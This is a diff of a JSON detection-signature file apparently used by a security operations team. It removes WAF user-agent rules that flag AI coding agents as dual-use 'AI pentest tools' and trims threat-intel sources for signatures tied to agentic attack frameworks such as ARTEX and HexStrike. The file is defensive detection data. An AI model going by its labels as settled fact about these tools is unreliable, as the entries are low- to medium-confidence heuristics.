-      "soc_action": "ENRICH",
-      "description": "Header Blitz Strike adds to most of its requests when the operator sets H1_USERNAME; a bug bounty convention used by other tools too",
-      "noise_guard": "上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/shinthink/blitzstrike/blob/9d7a6ecba034793fd757899de9a6424339fc9470/src/http.ts#L17",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Blitz Strike operators",
-        "framework": "blitzstrike",
-        "ioc_type": "http_header",
-        "reported": "2026-11-04",
-        "reporter": "ThreatDefence review of the Blitz Strike source code",
         "review_by": ""
       },
       "status": "ACTIVE",
@@ -7396,9 +4285,7 @@
       "source_id": "threatdefence-waf-signatures",
       "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
       "sources": [
-        "threatdefence-waf-signatures",
-        "threatdefence-agentic-iocs",
-        "stop-artex-iocs"
+        "threatdefence-waf-signatures"
       ],
       "extra": {
         "actor": "ARTEX operators",
@@ -7659,9 +4546,7 @@
       "source_id": "threatdefence-waf-signatures",
       "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
       "sources": [
-        "threatdefence-waf-signatures",
-        "threatdefence-agentic-iocs",
-        "stop-artex-iocs"
+        "threatdefence-waf-signatures"
       ],
       "extra": {
         "actor": "ARTEX operators",
@@ -7921,8 +4806,7 @@
       "source_id": "threatdefence-waf-signatures",
       "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
       "sources": [
-        "threatdefence-waf-signatures",
-        "threatdefence-agentic-iocs"
+        "threatdefence-waf-signatures"
       ],
       "extra": {
         "actor": "HexStrike operators",
@@ -7981,8 +4865,7 @@
       "source_id": "threatdefence-waf-signatures",
       "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
       "sources": [
-        "threatdefence-waf-signatures",
-        "threatdefence-agentic-iocs"
+        "threatdefence-waf-signatures"
       ],
       "extra": {
         "actor": "Cairn operators",
@@ -8139,58 +5022,6 @@
       "updated_at": "2026-12-29T11:16:48+08:00"
     },
     {
-      "fp_id": "AISIG-UA-60120D21",
-      "entity_name": "AI agent page readers (also legitimate use) (cairn, agent-zero)",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "USER_AGENT",
-      "match_mode": "contains",
-      "pattern": "Claude-User (claude-code/",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595",
-        "T1190"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "ThreatDefence WAF 签名组 `ai-agent-readers`（tier=log, op=contains, nocase=False, boundary=False）。",
-      "noise_guard": "WAF 处置等级=log；按上游规则大小写策略匹配",
-      "source_id": "threatdefence-waf-signatures",
-      "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
-      "sources": [
-        "threatdefence-waf-signatures"
-      ],
-      "extra": {
-        "boundary": false,
-        "frameworks": [
-          "cairn",
-          "agent-zero"
-        ],
-        "nocase": false,
-        "op": "contains",
-        "suricata_sids": [
-          "3801010",
-          "3801012",
-          "3801013",
-          "3801014"
-        ],
-        "waf_field": "user_agent",
-        "waf_group": "ai-agent-readers",
-        "waf_tier": "log"
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:48+08:00",
-      "last_verified": "2026-12-29T11:16:48+08:00",
-      "updated_at": "2026-12-29T11:16:48+08:00"
-    },
-    {
       "fp_id": "AISIG-UA-6E44EEC7",
       "entity_name": "Agentic framework user agents (artex, hexstrike, cyberstrikeai)",
       "category": "AI_PENTEST_TOOL",
@@ -8328,58 +5159,6 @@
       "updated_at": "2026-12-29T11:16:48+08:00"
     },
     {
-      "fp_id": "AISIG-UA-86118F19",
-      "entity_name": "AI agent page readers (also legitimate use) (cairn, agent-zero)",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "USER_AGENT",
-      "match_mode": "prefix",
-      "pattern": "QwenCode/",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595",
-        "T1190"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "ThreatDefence WAF 签名组 `ai-agent-readers`（tier=log, op=starts_with, nocase=False, boundary=False）。",
-      "noise_guard": "WAF 处置等级=log；按上游规则大小写策略匹配",
-      "source_id": "threatdefence-waf-signatures",
-      "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
-      "sources": [
-        "threatdefence-waf-signatures"
-      ],
-      "extra": {
-        "boundary": false,
-        "frameworks": [
-          "cairn",
-          "agent-zero"
-        ],
-        "nocase": false,
-        "op": "starts_with",
-        "suricata_sids": [
-          "3801010",
-          "3801012",
-          "3801013",
-          "3801014"
-        ],
-        "waf_field": "user_agent",
-        "waf_group": "ai-agent-readers",
-        "waf_tier": "log"
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:48+08:00",
-      "last_verified": "2026-12-29T11:16:48+08:00",
-      "updated_at": "2026-12-29T11:16:48+08:00"
-    },
-    {
       "fp_id": "AISIG-UA-8744EBD7",
       "entity_name": "Attack tool user agents seen with agentic frameworks (medium confidence) (artex, cairn, hexstrike)",
       "category": "AI_PENTEST_TOOL",
@@ -8408,9 +5187,7 @@
       "source_id": "threatdefence-waf-signatures",
       "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
       "sources": [
-        "threatdefence-waf-signatures",
-        "threatdefence-agentic-iocs",
-        "stop-artex-iocs"
+        "threatdefence-waf-signatures"
       ],
       "extra": {
         "actor": "ARTEX operators",
@@ -8514,67 +5291,6 @@
       "first_seen": "2026-12-29T11:16:48+08:00",
       "last_verified": "2026-12-29T11:16:52+08:00",
       "updated_at": "2026-12-29T11:16:52+08:00"
-    },
-    {
-      "fp_id": "AISIG-UA-8CFDBF28",
-      "entity_name": "AI agent page readers (also legitimate use) (cairn, agent-zero)",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "USER_AGENT",
-      "match_mode": "prefix",
-      "pattern": "agent-zero/",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "PROXY_DNS",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595",
-        "T1190"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "ThreatDefence WAF 签名组 `ai-agent-readers`（tier=log, op=starts_with, nocase=False, boundary=False）。",
-      "noise_guard": "WAF 处置等级=log；按上游规则大小写策略匹配",
-      "source_id": "threatdefence-waf-signatures",
-      "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
-      "sources": [
-        "threatdefence-waf-signatures",
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Agent Zero operators",
-        "boundary": false,
-        "framework": "agent-zero",
-        "frameworks": [
-          "cairn",
-          "agent-zero"
-        ],
-        "ioc_type": "user_agent",
-        "nocase": false,
-        "op": "starts_with",
-        "reported": "2026-11-21",
-        "reporter": "ThreatDefence review of the Agent Zero source code",
-        "review_by": "",
-        "suricata_sids": [
-          "3801010",
-          "3801012",
-          "3801013",
-          "3801014"
-        ],
-        "waf_field": "user_agent",
-        "waf_group": "ai-agent-readers",
-        "waf_tier": "log"
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:48+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
     },
     {
       "fp_id": "AISIG-UA-924A0BF4",
@@ -8879,9 +5595,7 @@
       "source_id": "threatdefence-waf-signatures",
       "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
       "sources": [
-        "threatdefence-waf-signatures",
-        "threatdefence-agentic-iocs",
-        "stop-artex-iocs"
+        "threatdefence-waf-signatures"
       ],
       "extra": {
         "actor": "ARTEX operators",
@@ -9165,58 +5879,6 @@
       "updated_at": "2026-12-29T11:16:48+08:00"
     },
     {
-      "fp_id": "AISIG-UA-D7D4A8ED",
-      "entity_name": "AI agent page readers (also legitimate use) (cairn, agent-zero)",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "USER_AGENT",
-      "match_mode": "prefix",
-      "pattern": "KimiCLI/",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595",
-        "T1190"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "ThreatDefence WAF 签名组 `ai-agent-readers`（tier=log, op=starts_with, nocase=False, boundary=False）。",
-      "noise_guard": "WAF 处置等级=log；按上游规则大小写策略匹配",
-      "source_id": "threatdefence-waf-signatures",
-      "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
-      "sources": [
-        "threatdefence-waf-signatures"
-      ],
-      "extra": {
-        "boundary": false,
-        "frameworks": [
-          "cairn",
-          "agent-zero"
-        ],
-        "nocase": false,
-        "op": "starts_with",
-        "suricata_sids": [
-          "3801010",
-          "3801012",
-          "3801013",
-          "3801014"
-        ],
-        "waf_field": "user_agent",
-        "waf_group": "ai-agent-readers",
-        "waf_tier": "log"
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:48+08:00",
-      "last_verified": "2026-12-29T11:16:48+08:00",
-      "updated_at": "2026-12-29T11:16:48+08:00"
-    },
-    {
       "fp_id": "AISIG-UA-E5D64E2B",
       "entity_name": "Agentic framework user agents (artex, hexstrike, cyberstrikeai)",
       "category": "AI_PENTEST_TOOL",
@@ -9406,58 +6068,6 @@
       "updated_at": "2026-12-29T11:16:48+08:00"
     },
     {
-      "fp_id": "AISIG-UA-F72DECD3",
-      "entity_name": "AI agent page readers (also legitimate use) (cairn, agent-zero)",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "USER_AGENT",
-      "match_mode": "prefix",
-      "pattern": "opencode/",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595",
-        "T1190"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "ThreatDefence WAF 签名组 `ai-agent-readers`（tier=log, op=starts_with, nocase=False, boundary=False）。",
-      "noise_guard": "WAF 处置等级=log；按上游规则大小写策略匹配",
-      "source_id": "threatdefence-waf-signatures",
-      "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
-      "sources": [
-        "threatdefence-waf-signatures"
-      ],
-      "extra": {
-        "boundary": false,
-        "frameworks": [
-          "cairn",
-          "agent-zero"
-        ],
-        "nocase": false,
-        "op": "starts_with",
-        "suricata_sids": [
-          "3801010",
-          "3801012",
-          "3801013",
-          "3801014"
-        ],
-        "waf_field": "user_agent",
-        "waf_group": "ai-agent-readers",
-        "waf_tier": "log"
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:48+08:00",
-      "last_verified": "2026-12-29T11:16:48+08:00",
-      "updated_at": "2026-12-29T11:16:48+08:00"
-    },
-    {
       "fp_id": "AISIG-UA-FC48A05D",
       "entity_name": "Agentic framework user agents (artex, hexstrike, cyberstrikeai)",
       "category": "AI_PENTEST_TOOL",
@@ -9486,9 +6096,7 @@
       "source_id": "threatdefence-waf-signatures",
       "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
       "sources": [
-        "threatdefence-waf-signatures",
-        "threatdefence-agentic-iocs",
-        "stop-artex-iocs"
+        "threatdefence-waf-signatures"
       ],
       "extra": {
         "actor": "ARTEX operators",
